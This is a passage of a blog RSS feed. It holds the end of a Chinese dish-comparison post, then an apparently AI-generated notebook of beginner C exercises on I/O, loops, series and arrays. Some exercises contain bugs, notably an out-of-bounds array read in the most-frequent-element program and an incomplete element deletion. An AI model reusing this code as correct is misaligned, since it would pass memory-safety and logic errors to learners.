+&lt;td&gt;依赖火候保持脆度，形态相对单一&lt;/td&gt;
+&lt;td&gt;刀工、火候变化可带来截然不同的成品&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;土豆炒肉更具可塑性&lt;/strong&gt;&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;汤汁与食材结合&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;汤汁分离，不易挂汁&lt;/td&gt;
+&lt;td&gt;天然淀粉使汤汁浓郁，完美包裹食材&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;土豆炒肉压倒性胜出&lt;/strong&gt;&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;饱腹与满足感&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;较弱，偏向菜肴属性&lt;/td&gt;
+&lt;td&gt;极强，兼具菜肴与准主食属性，“米饭杀手”&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;土豆炒肉压倒性胜出&lt;/strong&gt;&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;受众广泛性&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;部分人群不喜青椒的特殊味道&lt;/td&gt;
+&lt;td&gt;口味温和醇厚，几乎无人不爱，老少咸宜&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;土豆炒肉更具普适性&lt;/strong&gt;&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;p&gt;&lt;strong&gt;最终裁定&lt;/strong&gt;：青椒炒肉是一首节奏明快的摇滚乐，激情四射，但曲调相对简单；而土豆炒肉则是一部结构宏大的交响乐，它有清脆的序曲，有软糯的慢板，有焦香的华彩，最终汇聚成醇厚和谐的终章。它不仅仅是在满足口腹之欲，更是在构建一种味觉的深度和情感的慰藉。&lt;/p&gt;
+&lt;p&gt;因此，无论从烹饪的艺术性、口感的丰富度、风味的和谐度，还是从它作为“下饭神器”所带来的终极满足感来看，我们都可以满怀信心地宣布：&lt;strong&gt;土豆炒肉，是那道更卓越、更经典、更值得我们反复品味并深深爱恋的家常至味。&lt;/strong&gt;&lt;/p&gt;
+</content:encoded></item><item><title>c-code</title><link>https://blog.gonelove.de/posts/c-code/</link><guid isPermaLink="true">https://blog.gonelove.de/posts/c-code/</guid><description>C language code examples</description><pubDate>Wed, 15 Oct 2025 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;Of course, here are your C language files organized into a structured Markdown notebook. The code snippets have been categorized based on the primary programming concepts they demonstrate.&lt;/p&gt;
+&lt;h1&gt;C Language Programming Notebook&lt;/h1&gt;
+&lt;p&gt;This document contains a collection of C code examples, categorized by programming concepts, ranging from basic I/O to more complex topics like functions, arrays, and pointers.&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h2&gt;1. Basic I/O &amp;amp; Data Types&lt;/h2&gt;
+&lt;p&gt;Examples focusing on fundamental input/output operations and basic data type manipulations.&lt;/p&gt;
+&lt;h3&gt;1.1. Sum of Character ASCII Values&lt;/h3&gt;
+&lt;p&gt;This program reads three characters from the input, converts them to their integer ASCII values, and prints the sum.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (1).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main(){
+ char a,b,c;
+ scanf(&quot;%c%c%c&quot;,&amp;amp;a,&amp;amp;b,&amp;amp;c);
+ int as_a = a;
+ int as_b = b;
+ int as_c = c;
+ int x = as_a+as_b+as_c ;
+
+ printf(&quot;%d&quot;,x);
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;1.2. Formatted Date Parsing&lt;/h3&gt;
+&lt;p&gt;This code reads a date in &lt;code&gt;YYYY-MM-DD&lt;/code&gt; format and prints the year, month, and day on separate lines.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (2).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main(){
+    int y,m,d;
+    scanf(&quot;%d-%d-%d&quot;,&amp;amp;y,&amp;amp;m,&amp;amp;d);
+    printf(&quot;%d年\n%d月\n%d日\n&quot;,y,m,d);
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;1.3. Uppercase to Lowercase Conversion&lt;/h3&gt;
+&lt;p&gt;This program reads an uppercase character and converts it to its corresponding lowercase character by adding 32 to its ASCII value.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (3).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main() {
+    char x;
+    scanf(&quot;%c&quot;,&amp;amp;x);
+    char n = x + 32;
+    printf(&quot;%c&quot;,n);
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;hr /&gt;
+&lt;h2&gt;2. Conditional Logic (if-else, switch)&lt;/h2&gt;
+&lt;p&gt;Code that uses conditional statements to control the program flow.&lt;/p&gt;
+&lt;h3&gt;2.1. Piecewise Function Calculation&lt;/h3&gt;
+&lt;p&gt;Calculates the value of a function &lt;code&gt;f(x)&lt;/code&gt; which has different definitions based on whether &lt;code&gt;x&lt;/code&gt; is greater than or equal to zero.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (4).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+#include&amp;lt;math.h&amp;gt;
+
+void compute(float *x);
+
+int main() {
+    float x;
+    float y;
+    scanf(&quot;%f&quot;,&amp;amp;x);
+    if (x&amp;gt;=0) {
+        y=sqrt(x);
+    }
+    else {
+        y=(x+1)*(x+1)+2*x+1/x;
+    }
+    printf(&quot;f(x)=%.2f\n&quot;,y);
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;2.2. Odd/Even Number Transformation&lt;/h3&gt;
+&lt;p&gt;Reads an integer. If the number is odd, it doubles it. If it&apos;s even, it halves it.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (5).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+#include&amp;lt;math.h&amp;gt;
+
+int main() {
+    int x;
+    int y;
+    scanf(&quot;%d&quot;,&amp;amp;x);
+    if (x % 2 !=0) {
+        y = x*2;
+    }
+    else {
+        y=x/2;
+    }
+    printf(&quot;%d\n&quot;,y);
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;2.3. IP Address Validator&lt;/h3&gt;
+&lt;p&gt;Reads four integers representing an IP address and checks if each part is within the valid range of 0 to 255.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (6).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+#include&amp;lt;math.h&amp;gt;
+
+int main() {
+    int a,b,c,d;
+
+    scanf(&quot;%d.%d.%d.%d&quot;,&amp;amp;a,&amp;amp;b,&amp;amp;c,&amp;amp;d);
+    if ((a&amp;gt;= 0 &amp;amp;&amp;amp;a&amp;lt;= 255)&amp;amp;&amp;amp;(b&amp;gt;= 0 &amp;amp;&amp;amp;b&amp;lt;= 255)&amp;amp;&amp;amp;(c&amp;gt;= 0 &amp;amp;&amp;amp;c&amp;lt;= 255)&amp;amp;&amp;amp;(d&amp;gt;= 0 &amp;amp;&amp;amp;d&amp;lt;= 255)) {
+        printf(&quot;有效&quot;);
+    }
+    else {
+        printf(&quot;无效&quot;);
+    }
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;2.4. Greeting Selector (switch-case)&lt;/h3&gt;
+&lt;p&gt;Displays a different greeting based on the integer input (1 for morning, 2 for afternoon, 3 for night).&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (7).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+
+int main() {
+    int x;
+    scanf(&quot;%d&quot;,&amp;amp;x);
+    switch (x) {
+        case 1: {
+            printf(&quot;Good morning!&quot;);
+            break;
+        }
+        case 2: {
+            printf(&quot;Good afternoon!&quot;);
+            break;
+        }
+        case 3: {
+            printf(&quot;Good night!&quot;);
+            break;
+        }
+        default:printf(&quot;input error!&quot;);
+    }
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;2.5. Character Type Identifier&lt;/h3&gt;
+&lt;p&gt;Identifies whether the input character is an uppercase letter, lowercase letter, numeric character, or another type of character.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (8).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+
+int main() {
+    char ch;
+    ch = getchar();
+    
+    if (ch &amp;gt;= &apos;A&apos; &amp;amp;&amp;amp; ch &amp;lt;= &apos;Z&apos;) {
+        printf(&quot;It&apos;s a uppercase letter.&quot;);
+    } else if (ch &amp;gt;= &apos;a&apos; &amp;amp;&amp;amp; ch &amp;lt;= &apos;z&apos;) {
+        printf(&quot;It&apos;s a lowercase letter.&quot;);
+    } else if (ch &amp;gt;= &apos;0&apos; &amp;amp;&amp;amp; ch &amp;lt;= &apos;9&apos;) {
+        printf(&quot;It&apos;s a numeric character.&quot;);
+    } else {
+        printf(&quot;It&apos;s a other character.&quot;);
+    }
+    
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;2.6. Simple Calculator&lt;/h3&gt;
+&lt;p&gt;Performs addition, subtraction, multiplication, or division based on the operator character entered between two numbers. Includes error handling for division by zero.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (9).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main() {
+    float a,b,x;
+    char c;
+    scanf(&quot;%f%c%f&quot;,&amp;amp;a,&amp;amp;c,&amp;amp;b);
+    if(c==&apos;+&apos;) {
+        x=a+b;
+        printf(&quot;%.2f%c%.2f=%.2f&quot;,a,c,b,x);
+    }
+    else if(c==&apos;-&apos;) {
+        x=a-b;
+        printf(&quot;%.2f%c%.2f=%.2f&quot;,a,c,b,x);
+    }
+    else if(c==&apos;*&apos;) {
+        x=a*b;
+        printf(&quot;%.2f%c%.2f=%.2f&quot;,a,c,b,x);
+    }
+    else if(c==&apos;/&apos; &amp;amp;&amp;amp; b!=0) {
+        x=a/b;
+        printf(&quot;%.2f%c%.2f=%.2f&quot;,a,c,b,x);
+    }
+    else if(c==&apos;/&apos; &amp;amp;&amp;amp; b == 0) {
+        printf(&quot;input error!&quot;);
+    }
+    else {
+        printf(&quot;input error!&quot;);
+    }
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;2.7. Tiered Electricity Bill Calculator&lt;/h3&gt;
+&lt;p&gt;Calculates an electricity bill based on a tiered rate system. The cost per unit increases as consumption crosses certain thresholds.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (11).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main(){
+    int x;
+    float m = 0;
+    scanf(&quot;%d&quot;,&amp;amp;x);
+    if (x &amp;gt;= 0 &amp;amp;&amp;amp; x &amp;lt;= 200){
+        m = x*0.5;
+        printf(&quot;charge:%.2f&quot;,m);
+    }
+    else if (x &amp;gt;= 201 &amp;amp;&amp;amp; x &amp;lt;= 400){
+        m = 100+(x-200)*0.65;
+        printf(&quot;charge:%.2f&quot;,m);
+    }
+    else if (x &amp;gt;= 401 &amp;amp;&amp;amp; x &amp;lt;= 600){
+        m = 230+(x-400)*0.8;
+        printf(&quot;charge:%.2f&quot;,m);
+    }
+    else if (x &amp;gt;= 601){
+        m = 390+(x-600)*1.0;
+        printf(&quot;charge:%.2f&quot;,m);
+    }
+    else if (x&amp;lt;0){
+        printf(&quot;input error!&quot;);
+    }
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;hr /&gt;
+&lt;h2&gt;3. Loops (for, while)&lt;/h2&gt;
+&lt;p&gt;Programs that utilize loops for repetition, iteration, and pattern generation.&lt;/p&gt;
+&lt;h3&gt;3.1. Integer Reversal&lt;/h3&gt;
+&lt;p&gt;This program reads an integer and prints its digits in reverse order.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main.c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main(){
+    int num;
+    int temp;
+    int rev = 0;
+    scanf(&quot;%d&quot;,&amp;amp;num);
+    while(num !=0){
+        temp = num % 10;
+        num = num / 10;
+        rev = rev * 10 + temp;
+    }
+    printf(&quot;%d&quot;,rev);
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;3.2. Fibonacci Sequence Generator&lt;/h3&gt;
+&lt;p&gt;Generates and prints the first &lt;code&gt;n&lt;/code&gt; numbers of the Fibonacci sequence.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (14).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main() {
+	int i = 1;
+	int j = 1;
+	int sum = 1;
+	int n;
+	scanf(&quot;%d&quot;, &amp;amp;n);
+	if (n &amp;gt;= 1) {
+		printf(&quot;%d&quot;, i);
+	}
+	if (n &amp;gt;= 2) {
+		printf(&quot;% d&quot;, j);
+	}
+	for (int m = 3; m &amp;lt;= n; m++) {
+		sum = j + i;
+		printf(&quot; %d&quot;, sum);
+		i = j;
+		j = sum;
+	}
+	return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;3.3. Parallelogram of Stars&lt;/h3&gt;
+&lt;p&gt;Uses nested loops to print a parallelogram of stars with &lt;code&gt;n&lt;/code&gt; rows and &lt;code&gt;m&lt;/code&gt; columns.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (17).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+int main() {
+    int n,m;
+    scanf(&quot;%d%d&quot;, &amp;amp;n,&amp;amp;m);
+
+    for(int i = 0; i &amp;lt; n; i++) {  // 控制行数
+        // 打印空格
+        for(int j = 0; j &amp;lt; n - i - 1; j++) {
+            printf(&quot; &quot;);
+        }
+        // 打印星号
+        for(int k = 0; k &amp;lt; m; k++) {
+            printf(&quot;*&quot;);
+        }
+        printf(&quot;\n&quot;);  // 换行
+    }
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;3.4. Nested Loops for Combinations (Coin Problem)&lt;/h3&gt;
+&lt;p&gt;Uses three nested loops to find all possible combinations of 10, 5, and 1 unit coins that sum up to a given amount of money.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (20).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main(){
+    float money;
+    scanf(&quot;%f&quot;,&amp;amp;money);
+    for(int a = 0 ; a &amp;lt;=3;a++){
+        for(int b = 0; b&amp;lt;= 6;b++){
+            for(int c = 0; c&amp;lt;=30;c++){
+                if(a*10 + b*5 + c*1 == 10*money){
+                    printf(&quot;(%d,%d,%d)\n&quot;,a,b,c);
+                }
+            }
+        }
+    }
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;3.5. Nested Loops for Permutations&lt;/h3&gt;
+&lt;p&gt;Generates all unique 3-digit numbers that can be formed using the digits &lt;code&gt;n&lt;/code&gt;, &lt;code&gt;n+1&lt;/code&gt;, &lt;code&gt;n+2&lt;/code&gt;, and &lt;code&gt;n+3&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (22).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main(){
+    int n;
+    int count = 0;
+    scanf(&quot;%d&quot;,&amp;amp;n);
+    for(int a = n; a&amp;lt;=n+3;a++){
+        for(int b = n; b&amp;lt;=n+3;b++){
+            for(int c = n; c&amp;lt;=n+3;c++){
+                if(a != b &amp;amp;&amp;amp; a != c &amp;amp;&amp;amp; b != c){
+                printf(&quot;%d%d%d &quot;,a,b,c);
+                count++;
+                }
+            }
+        }
+    }
+    printf(&quot;\ncount=%d&quot;,count);
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;3.6. Nested Loops for Equation Solver&lt;/h3&gt;
+&lt;p&gt;Finds integer solutions (between 1 and 20) for the linear equation &lt;code&gt;ax + by + cz = 20&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (23).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main(){
+    int a,b,c;
+    scanf(&quot;%d%d%d&quot;,&amp;amp;a,&amp;amp;b,&amp;amp;c);
+    for(int x = 1; x&amp;lt;=20;x++){
+        for(int y = 1; y&amp;lt;=20;y++){
+            for(int z = 1; z&amp;lt;=20;z++){
+                if(a*x+b*y+c*z == 20){
+                printf(&quot;x,y,z: %d,%d,%d\n&quot;,x,y,z);
+                }
+            }
+        }
+    }
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;hr /&gt;
+&lt;h2&gt;4. Mathematical Algorithms&lt;/h2&gt;
+&lt;p&gt;Implementations of various mathematical calculations and series.&lt;/p&gt;
+&lt;h3&gt;4.1. Sum of a Fraction Series&lt;/h3&gt;
+&lt;p&gt;Calculates the sum of the first &lt;code&gt;n&lt;/code&gt; terms of the series: 1/2 + 2/3 + 3/5 + 5/8 + ...&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (10).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+
+int main() {
+    int n;
+    scanf(&quot;%d&quot;, &amp;amp;n);
+
+    if (n &amp;lt;= 0) {
+        printf(&quot;input error!\n&quot;);
+        return 0;
+    }
+
+    float sum = 0.0f;
+    int numerator = 1, denominator = 2;
+
+    for (int i = 0; i &amp;lt; n; i++) {
+        sum += (float)numerator / denominator;
+        
+        // 更新分子和分母
+        int next_numerator = denominator;
+        int next_denominator = numerator + denominator;
+        
+        numerator = next_numerator;
+        denominator = next_denominator;
+    }
+
+    printf(&quot;sum=%.2f\n&quot;, sum);
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;4.2. Approximation of &apos;e&apos;&lt;/h3&gt;
+&lt;p&gt;Approximates the value of the mathematical constant &apos;e&apos; by summing the first &lt;code&gt;n&lt;/code&gt; terms of the series: 1 + 1/1! + 1/2! + 1/3! + ...&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (12).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+
+int main() {
+    int n;
+    scanf(&quot;%d&quot;, &amp;amp;n);
+
+    if (n &amp;lt;= 0) {
+        printf(&quot;input error!\n&quot;);
+        return 0;
+    }
+
+    double e = 1.0;     // 初始值为1
+    double factorial = 1.0; // 用于计算阶乘
+
+    for (int i = 1; i &amp;lt; n; i++) {
+        factorial *= i;            // 计算i的阶乘
+        e += 1.0 / factorial;     // 加上当前项
+    }
+
+    printf(&quot;%.12lf\n&quot;, e);
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;4.3. GCD &amp;amp; LCM&lt;/h3&gt;
+&lt;p&gt;Calculates the Greatest Common Divisor (GCD) and Least Common Multiple (LCM) of two integers using the Euclidean algorithm.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (13).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+
+int main() {
+    int m, n;
+    scanf(&quot;%d %d&quot;, &amp;amp;m, &amp;amp;n);
+
+    // 计算 GCD（辗转相除法）
+    int a = m, b = n;
+    
+    while (b != 0) {
+        int temp = b;
+        b = a % b;
+        a = temp;
+    }
+    int gcd = a;
+
+    // 计算 LCM
+    int lcm = (m / gcd) * n;  // 防止 m * n 溢出
+
+    // 输出结果
+    printf(&quot;the greatest common divisor:%d\n&quot;, gcd);
+    printf(&quot;the minimum common multiple:%d\n&quot;, lcm);
+
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;4.4. Sum of &lt;code&gt;a + aa + aaa + ...&lt;/code&gt; Series&lt;/h3&gt;
+&lt;p&gt;Calculates the sum of the series &lt;code&gt;a + aa + aaa + ...&lt;/code&gt; for &lt;code&gt;n&lt;/code&gt; terms. For example, if a=2 and n=3, it calculates 2 + 22 + 222.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (18).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+
+int main() {
+    int a, n;
+    long long sum = 0;
+    long long term = 0;
+
+    scanf(&quot;%d %d&quot;, &amp;amp;a, &amp;amp;n);
+
+    for (int i = 0; i &amp;lt; n; i++) {
+        term = term * 10 + a;
+        sum += term;
+    }
+
+    printf(&quot;%lld\n&quot;, sum);
+
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;4.5. Harmonic and Alternating Series Sum&lt;/h3&gt;
+&lt;p&gt;For three given integer inputs (&lt;code&gt;n&lt;/code&gt;), this code calculates the sum of the harmonic series (1 + 1/2 + 1/3 + ... + 1/n) and the alternating harmonic series (1 - 1/2 + 1/3 - ...).&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (19).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+
+int main() {
+    int n_values[3];
+    float x_sums[3];
+    float y_sums[3];
+    int i, j;
+
+    scanf(&quot;%d %d %d&quot;, &amp;amp;n_values[0], &amp;amp;n_values[1], &amp;amp;n_values[2]);
+
+    for (j = 0; j &amp;lt; 3; j++) {
+        int n = n_values[j];
+        float current_x_sum = 0.0L;
+        float current_y_sum = 0.0L;
+
+        for (i = 1; i &amp;lt;= n; i++) {
+            float term = 1.0L / (float)i;
+            current_x_sum += term;
+            if (i % 2 == 1) {
+                current_y_sum += term;
+            } else {
+                current_y_sum -= term;
+            }
+        }
+        x_sums[j] = current_x_sum;
+        y_sums[j] = current_y_sum;
+    }
+
+    printf(&quot;x序列的和分别为：%.5f %.5f %.5f\n&quot;, x_sums[0], x_sums[1], x_sums[2]);
+    printf(&quot;y序列的和分别为：%.5f %.5f %.5f\n&quot;, y_sums[0], y_sums[1], y_sums[2]);
+
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;hr /&gt;
+&lt;h2&gt;5. Arrays&lt;/h2&gt;
+&lt;p&gt;Examples involving data storage and manipulation using one-dimensional and two-dimensional arrays.&lt;/p&gt;
+&lt;h3&gt;5.1. One-Dimensional Arrays&lt;/h3&gt;
+&lt;h4&gt;5.1.1. Replace Negative Numbers with Zero&lt;/h4&gt;
+&lt;p&gt;Reads &lt;code&gt;n&lt;/code&gt; integers into an array and replaces any negative numbers with 0 before printing the result.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main.cpp&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+int main()
+{
+    int n,i;
+    scanf(&quot;%d&quot;,&amp;amp;n);
+    int a[n];
+
+    for(i=0;i&amp;lt;n;i++)
+    {
+        int *p = &amp;amp;a[i];
+        scanf(&quot;%d&quot;, p);
+
+        if(*p&amp;lt;0) {
+            *p=0;
+        } 
+        a[i]=*p;
+    }
+
+    for(int j=0;j&amp;lt;n;j++) {
+        printf(&quot;%d &quot;, a[j]);
+    }
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h4&gt;5.1.2. Array Reversal&lt;/h4&gt;
+&lt;p&gt;Reverses the elements of a 10-element integer array in-place.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (21).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+int main()
+{
+   int a[10]={0};
+   int x;
+   int temp = 0;
+   int i;
+   for(int i = 0;i&amp;lt;10;i++){
+       scanf(&quot;%d&quot;,&amp;amp;x);
+       a[i]=x;
+   }
+   for(int j = 0;j&amp;lt;5;j++){
+       temp=a[j];
+       a[j]=a[9-j];
+       a[9-j]=temp;
+   }
+   for(i = 0; i&amp;lt;10; i++)
+        printf(&quot;%d &quot;, a[i]);
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h4&gt;5.1.3. Deleting an Element from an Array&lt;/h4&gt;
+&lt;p&gt;Searches for a number in a pre-defined array. If found, it removes the first occurrence by shifting subsequent elements to the left.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (24).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main() {
+    int arr[10] ={12,45,87,64,15,-47,69,16,63,36};
+    int num;
+    int pin = 0;
+    scanf(&quot;%d&quot;,&amp;amp;num);
+    for(int i =0;i&amp;lt;10;i++){
+        if(arr[i]==num){
+            pin = 1;
+            for(int j = i;j&amp;lt;9;j++){
+                arr[j]=arr[j+1];
+            }
+        }
+    }
+    if(pin == 1){
+        for (int i = 0; i &amp;lt; 10; i++) {
+        printf(&quot;%d &quot;, arr[i]);
+    }
+    printf(&quot;\n&quot;);}
+    else{
+        printf(&quot;Not Found!&quot;);
+    }
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h4&gt;5.1.4. Inserting an Element into a Sorted Array&lt;/h4&gt;
+&lt;p&gt;Inserts a number into a pre-defined sorted array and then re-sorts the array to maintain ascending order using a bubble sort.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (25).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+int main()
+{
+    int a[10]={2,5,6,8,11,15,17,20,25};
+    int x;
+    int i=0;
+    int temp = 0;
+    int n = 10;
+    int m = 0;
+    scanf(&quot;%d&quot;,&amp;amp;m);
+    a[9]=m;
+    for(x = 0;x&amp;lt;10;x++){
+        for (int y = 0 ; y&amp;lt; 9 - x;y++){
+        if(a[y]&amp;gt;a[y+1]){
+            temp = a[y];
+            a[y]=a[y+1];
+            a[y+1]=temp;
+        }
+    }
+    }
+
+   for(i = 0; i&amp;lt;n; i++)
+        printf(&quot;%d &quot;, a[i]);
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h4&gt;5.1.5. Finding the Most Frequent Element&lt;/h4&gt;
+&lt;p&gt;Finds the number that appears most frequently in an array of 12 integers and prints the number and its frequency.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (27).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+
+int main() {
+    int a[12];
+	int current_count = 0;
+	int max_times =0;
+	int most_number=0;
+	for (int i = 0; i &amp;lt; 12; i++) {
+		scanf(&quot;%d&quot;, &amp;amp;a[i]);
+	}
+	for(int i = 0;i&amp;lt;12;i++){
+		current_count = 0;
+		for(int j =0;j&amp;lt;=12;j++){
+			if(a[j]==a[i]){
+				current_count++;
+			}
+		}
+		if(current_count &amp;gt; max_times){
+			max_times = current_count;
+			most_number = a[i];
+		}
+	}
+	
+	printf(&quot;num: %d, times=%d\n&quot;, most_number, max_times);
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h4&gt;5.1.6. Partitioning an Array&lt;/h4&gt;
